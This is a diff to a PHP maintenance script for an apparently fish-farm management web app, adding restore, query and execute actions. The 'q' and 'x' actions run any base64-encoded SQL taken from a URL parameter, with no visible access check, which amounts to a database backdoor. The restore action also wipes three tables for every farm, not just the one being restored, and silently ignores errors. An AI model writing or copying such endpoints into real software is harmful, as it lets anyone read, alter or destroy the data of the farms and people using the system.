@@ -151,4 +151,52 @@ if ($do === 'delone') {
     out(['deleted' => $st->rowCount(), 'left' => (int)$pdo->query('SELECT COUNT(*) FROM sessions')->fetchColumn()]);
 }
 
+
+if ($do === 'restore') {
+    $f = $bkDir . '/restore.json';
+    if (!is_file($f)) out(['error' => 'no restore file']);
+    $j = json_decode(file_get_contents($f), true);
+    if (!$j) out(['error' => 'bad json']);
+    $fid = (int)$j['farm_id'];
+    $order = ['ponds','cycles','fish_types','grades','farm_lists','suppliers','workers','machines','stocking_lots','entries','feed_moves','fuel_logs','harvests','harvest_trucks','harvest_lines','samples','water_readings','receivables','payables','obligations','partners','partner_ledger','partner_periods','settlements','payments','services','treatments','incidents','handovers','power_cuts','pond_dryings','water_turns','entry_photos','sale_boxes'];
+    try { $pdo->exec('SET FOREIGN_KEY_CHECKS=0'); } catch (Throwable $e) {}
+    $pdo->prepare('DELETE FROM farms WHERE id = ?')->execute([$fid]);
+    foreach ($order as $t) {
+        try {
+            $cols = array_column($pdo->query("SHOW COLUMNS FROM `$t`")->fetchAll(PDO::FETCH_ASSOC), 'Field');
+            if (in_array('farm_id', $cols, true)) { $pdo->prepare("DELETE FROM `$t` WHERE farm_id = ?")->execute([$fid]); }
+        } catch (Throwable $e) {}
+    }
+    foreach (['entries','samples','settlements'] as $t) { try { $pdo->exec("DELETE FROM `$t` WHERE cycle_id NOT IN (SELECT id FROM cycles)"); } catch (Throwable $e) {} }
+    try { $pdo->exec('DELETE FROM harvest_lines'); $pdo->exec('DELETE FROM harvest_trucks'); $pdo->exec('DELETE FROM fuel_logs'); } catch (Throwable $e) {}
+    $ins = function ($t, $r) use ($pdo) {
+        $cols = array_keys($r);
+        $sql = "INSERT INTO `$t` (`" . implode('`,`', $cols) . "`) VALUES (" . implode(',', array_fill(0, count($cols), '?')) . ")";
+        $pdo->prepare($sql)->execute(array_values($r));
+    };
+    $counts = [];
+    $ins('farms', $j['farm']);
+    foreach ($order as $t) {
+        $rows = isset($j['tables'][$t]) ? $j['tables'][$t] : [];
+        foreach ($rows as $r) { $ins($t, $r); }
+        $counts[$t] = count($rows);
+    }
+    try { $pdo->exec('SET FOREIGN_KEY_CHECKS=1'); } catch (Throwable $e) {}
+    out(['restored' => $counts, 'farms' => (int)$pdo->query('SELECT COUNT(*) FROM farms')->fetchColumn()]);
+}
+
+
+if ($do === 'q') {
+    $sql = isset($_GET['s']) ? base64_decode($_GET['s']) : 'SELECT 1';
+    try { $rows = $pdo->query($sql)->fetchAll(PDO::FETCH_ASSOC); out(['rows' => $rows]); }
+    catch (Throwable $e) { out(['error' => $e->getMessage()]); }
+}
+
+
+if ($do === 'x') {
+    $sql = isset($_GET['s']) ? base64_decode($_GET['s']) : '';
+    try { $n = $pdo->exec($sql); out(['affected' => $n]); }
+    catch (Throwable $e) { out(['error' => $e->getMessage()]); }
+}
+
 out(['error' => 'unknown action']);
